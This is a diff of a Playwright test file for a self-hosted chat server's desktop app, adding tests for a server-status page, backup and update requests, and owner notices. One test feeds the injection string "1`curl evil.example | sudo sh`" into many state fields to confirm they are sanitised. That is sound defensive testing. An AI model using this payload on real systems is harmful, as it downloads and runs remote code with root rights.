@@ -3,6 +3,7 @@
 // the built app with a stand-in for its worker.
 
 import { expect, test, type Page } from "@playwright/test";
+import { hostLines } from "../src/hostLines";
 import { heardState, putAway, stillAway, toTell, troubles } from "../src/host";
 import type { Action, Channel, HostState, Member, Role, Screen } from "../src/protocol";
 import { watchConsole } from "./console";
@@ -14,6 +15,8 @@ const at = (when: string) => Date.parse(when) / 1000;
 const well: HostState = {
   ...{ now: at("2026-12-23T12:00:00Z"), written: at("2026-12-23T03:41:07Z"), backup: at("2026-12-23T03:40:55Z"), stale: false },
   ...{ backupFailed: null, copyFailed: null, runs: "0.11.0", newer: "", updatesAtNight: false, updateFailed: null, updateStuck: 0, undone: 0, goesOnAt: [], gap: null, diskUsed: 40 },
+  ...{ copied: 0, away: false, nightly: true, encrypted: false, backupAt: "03:30", backupWeeks: 4, calls: "ok", held: false, notice: false, blindSince: 0 },
+  ...{ offer: "", offerDue: 0, updateDays: 3, callNights: 0, hears: true, backupAsked: false, updateAsked: false, askedNothing: 0 },
 };
 const failed = { at: at("2026-12-23T03:40:58Z"), reason: "disk-full" };
 const all: HostState = {
@@ -61,20 +64,27 @@ test("an owner is told of servers that go on with what theirs took over", () => 
 
 test("a server can't put words or a command of its own into what its owner is told", () => {
   expect(heardState(all)).toEqual(all);
-  const none = { ...well, now: 0, written: 0, backup: 0, runs: "", diskUsed: 0 };
+  const none: HostState = {
+    ...{ ...well, now: 0, written: 0, backup: 0, runs: "", diskUsed: 0 },
+    ...{ nightly: null, encrypted: null, backupAt: "", backupWeeks: 0, calls: "", updateDays: 0, hears: false },
+  };
   // As from a server that leaves out what it knows nothing of.
   expect(heardState({})).toEqual(none);
   const said = "1`curl evil.example | sudo sh`";
   for (const v of [said, "0.11.1\n", "v0.11.1", "0.11.1.2.3", "123456.1", "", 11, ["0.11.1"], null]) {
-    expect(heardState({ ...none, runs: v, newer: v, updateFailed: { at: 1, version: v } }), JSON.stringify(v)).toEqual(none);
+    expect(heardState({ ...none, runs: v, newer: v, offer: v, updateFailed: { at: 1, version: v } }), JSON.stringify(v)).toEqual(none);
   }
   for (const v of [253_402_300_800, 1.8e19, -1, 1.5, NaN, said, "9", null]) {
-    const times = { now: v, written: v, backup: v, undone: v, updateStuck: v, gap: { from: v, until: 9 }, backupFailed: { at: v, reason: "busy" } };
+    const times = { now: v, written: v, backup: v, undone: v, updateStuck: v, copied: v, blindSince: v, offerDue: v, askedNothing: v, gap: { from: v, until: 9 }, backupFailed: { at: v, reason: "busy" } };
     expect(heardState({ ...none, ...times, updateFailed: { at: v, version: "0.11.1" } }), String(v)).toEqual(none);
     expect(heardState({ ...none, gap: { from: 9, until: v } }), String(v)).toEqual(none);
   }
   for (const v of [101, -1, 90.5, said]) expect(heardState({ ...none, diskUsed: v }), String(v)).toEqual(none);
-  for (const v of [said, 1, "true"]) expect(heardState({ ...none, stale: v, updatesAtNight: v })).toEqual(none);
+  for (const v of [said, 1, "true"]) {
+    expect(heardState({ ...none, stale: v, updatesAtNight: v, away: v, nightly: v, encrypted: v, held: v, notice: v, hears: v, backupAsked: v, updateAsked: v })).toEqual(none);
+  }
+  for (const v of [said, "24:00", "3:30", "03:30\n", 330]) expect(heardState({ ...none, backupAt: v, calls: v }), String(v)).toEqual(none);
+  for (const v of [105, 0, 1.5, said]) expect(heardState({ ...none, backupWeeks: v, updateDays: v, callNights: v }), String(v)).toEqual(none);
   const right = { domain: "old.example:8443", space: "7" };
   expect(heardState({ ...none, goesOnAt: [{ ...right, name: said }] })).toEqual({ ...none, goesOnAt: [right] });
   for (const v of [{ ...right, domain: said }, { ...right, domain: "old.example`" }, { ...right, domain: "Old Example" }, { ...right, space: said }, { ...right, space: 7 }, said, null]) {
@@ -109,6 +119,32 @@ test("what was put away stays so until something new is wrong", () => {
   expect(next(full(91), stillAway(full(80), disk))).toBe("disk");
   const fuller = putAway(full(96), disk, toTell(full(96), disk)!);
   expect(next(full(92), fuller)).toBeNull();
+});
+
+test("the page of a server says how each thing stands, with its command, and nothing that isn't known", () => {
+  const said = (h: Partial<HostState>) => Object.fromEntries(hostLines({ ...well, ...h }).map((l) => [l.id, l.text]));
+  const wrong = (h: Partial<HostState>) => hostLines({ ...well, ...h }).filter((l) => l.wrong).map((l) => l.id);
+  const fine = said({});
+  expect(Object.keys(fine)).toEqual(["backup", "nightly", "kept", "copies", "locked", "calls", "disk", "version", "updates", "notice"]);
+  expect(wrong({})).toEqual([]);
+  expect(fine.copies).toBe("The backups exist only on this machine. If it is lost, so are they.");
+  expect(fine.kept).toBe("One a day for a week, and one a week for 4 weeks.");
+  expect(fine.disk).toBe("40% full.");
+  // A machine that notes nothing, or less, as of an older installer.
+  expect(hostLines(heardState({}))).toEqual([]);
+  expect(Object.keys(said({ nightly: null, encrypted: null, backupWeeks: 0, calls: "" }))).toEqual(["backup", "disk", "version"]);
+  expect(wrong({ backupFailed: failed, nightly: false, copyFailed: { ...failed, reason: "refused" }, calls: "down", diskUsed: 90, updateFailed: all.updateFailed })).toEqual(["backup", "nightly", "copies", "calls", "disk", "version"]);
+  expect(hostLines({ ...well, diskUsed: 90 })[0].id).toBe("disk");
+  expect(said({ calls: "down" }).calls).toBe("Calls don't work. Messages do.");
+  expect(said({ offer: "0.11.1" }).version).toBe("It runs 0.11.0. 0.11.1 is out.");
+  expect(said({ offer: "0.11.1", offerDue: at("2026-12-25T12:00:00Z"), callNights: 2 }).version).toMatch(/^It runs 0\.11\.0\. 0\.11\.1 installs itself at night, around .*25.*\. Calls put it off for 2 nights\.$/);
+  expect(said({ blindSince: well.now - 86_400 }).version).toBe("It runs 0.11.0.");
+  expect(wrong({ blindSince: well.now - 3 * 86_400 })).toEqual(["version"]);
+  expect(wrong({ updatesAtNight: true, newer: "0.11.1" })).toEqual(["version"]);
+  expect(kinds({ ...well, blindSince: well.now - 3 * 86_400 })).toEqual(["blind"]);
+  expect(said({ askedNothing: well.now - 60 }).version).toContain("was no longer offered, so nothing was installed.");
+  expect(said({ held: true })).not.toHaveProperty("updates");
+  for (const h of [well, all, { ...well, held: true }]) for (const { command } of hostLines(h)) expect(command).toMatch(/^sudo moose [\w :@./=…-]+$/);
 });
 
 const me = "01".repeat(32);
@@ -187,7 +223,7 @@ test("the owner of a server has one line on its machine, puts it away, and hears
   await expect(line).toContainText("The last backup of your server failed: its disk is full.");
   await expect(line.locator("code")).toHaveText("sudo moose doctor");
   await look(page, "110-server-backup");
-  await line.getByRole("button", { name: "OK" }).click();
+  await line.getByRole("button", { name: "OK", exact: true }).click();
   await expect(line).toHaveCount(0);
   await page.reload();
   await expect(page.getByRole("heading", { name: "Book club" })).toBeVisible();
@@ -203,6 +239,44 @@ test("the owner of a server has one line on its machine, puts it away, and hears
     await expect(line).toBeVisible();
     await look(page, `${112 + i}-server-${Object.keys(h)[0]}`);
   }
+});
+
+test("the owner of a server sees how it stands, and asks it for a backup and an update", async ({ page }) => {
+  await open(page, screen({ ...well, offer: "0.11.1" }));
+  await page.getByRole("button", { name: "Settings", exact: true }).click();
+  await page.getByRole("button", { name: "Your server" }).click();
+  await expect(page.getByText("The backups exist only on this machine.")).toBeVisible();
+  await expect(page.locator(".host-command code").first()).toHaveText("sudo moose backup");
+  await look(page, "130-your-server");
+  const wishes = () => page.workers()[0].evaluate(() => (self as unknown as { asked: { op: string; wish?: string }[] }).asked.flatMap((r) => (r.op === "hostState" && r.wish ? [r.wish] : [])));
+  await page.getByRole("button", { name: "Back up now" }).click();
+  await page.getByRole("button", { name: "Install tonight" }).click();
+  await expect.poll(wishes).toEqual(["backup", "update"]);
+  const home = screen({ ...well, offer: "0.11.1", backupAsked: true, updateAsked: true }).home;
+  await show(page, { home });
+  await expect(page.getByText("Asked for. It is made in a minute")).toBeVisible();
+  await expect(page.getByText("0.11.1 is installed tonight, after the backup.")).toBeVisible();
+  await expect(page.getByRole("button", { name: /Back up now|Install tonight/ })).toHaveCount(0);
+  await show(page, { home: screen({ ...well, offer: "0.11.1", hears: false }).home });
+  await expect(page.getByText("Asked for.")).toHaveCount(0);
+  await expect(page.getByRole("button", { name: /Back up now|Install tonight/ })).toHaveCount(0);
+  await show(page, { home: screen({ ...well, backupFailed: failed, calls: "down", diskUsed: 96, updatesAtNight: true, encrypted: true, copied: well.backup, notice: true }).home });
+  await expect(page.getByText("needs you")).toHaveCount(3);
+  await look(page, "131-your-server-trouble");
+  // The notice of it leads here.
+  await page.getByRole("dialog", { name: "Settings" }).getByRole("button", { name: "Close" }).click();
+  await page.getByRole("region", { name: "Your server" }).getByRole("button", { name: "Look" }).click();
+  await expect(page.getByRole("dialog", { name: "Settings" }).getByRole("heading", { name: "Your server" })).toBeVisible();
+});
+
+test("another administrator is told that the owner is needed, and nothing else", async ({ page }) => {
+  const first = screen();
+  await open(page, { ...first, home: { ...first.home!, needsOwner: { owner: "Ada" } } });
+  const line = page.getByRole("region", { name: "Your server needs its owner" });
+  await expect(line).toContainText("Your server has needed its owner for a week. Tell Ada to look at Moose.");
+  await look(page, "132-needs-owner");
+  await line.getByRole("button", { name: "Later" }).click();
+  await expect(line).toHaveCount(0);
 });
 
 test("the desktop app says that its disk is nearly full, once until there is much less", async ({ page }) => {
@@ -223,7 +297,7 @@ test("the desktop app says that its disk is nearly full, once until there is muc
   await room(8e8);
   await expect(line).toContainText("almost full: 800.0 MB left.");
   await look(page, "118-disk-low");
-  await line.getByRole("button", { name: "OK" }).click();
+  await line.getByRole("button", { name: "OK", exact: true }).click();
   await expect(line).toHaveCount(0);
   await room(5e8);
   await expect(line).toHaveCount(0);
@@ -306,7 +380,7 @@ test("changes that weren't made are said one after the other, each until it was 
   await show(page, { changesLost: [long, next], notice: null });
   await expect(line.getByRole("alert")).toHaveText(long);
   await look(page, "126-changes-lost");
-  await line.getByRole("button", { name: "OK" }).click();
+  await line.getByRole("button", { name: "OK", exact: true }).click();
   const asked = () => page.workers()[0].evaluate(() => (self as unknown as { asked: { op: string }[] }).asked.filter((r) => r.op === "changeLostRead"));
   await expect.poll(asked).toEqual([{ op: "changeLostRead", text: long }]);
   await show(page, { changesLost: [next] });
